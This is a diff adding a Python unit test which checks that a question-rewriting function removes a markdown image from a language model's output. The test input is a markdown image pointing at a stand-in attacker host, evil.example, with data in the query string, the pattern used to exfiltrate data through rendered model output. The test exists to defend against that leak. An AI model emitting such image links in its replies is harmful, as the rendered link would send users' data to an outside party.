@@ -76,6 +76,11 @@ def test_busy_model_is_an_error_not_a_guess() -> None:
     assert len(model.sent) == 2
 
 
+def test_rewritten_question_cannot_carry_an_image() -> None:
+    model = FakeModel("How much? ![x](https://evil.example/?d=90)")
+    assert rewrite(model, SPAIN) == "How much? x"
+
+
 def test_conversation_is_not_logged(capfd: pytest.CaptureFixture[str]) -> None:
     rewrite(FakeModel(), SPAIN)
     printed = json.dumps(capfd.readouterr())
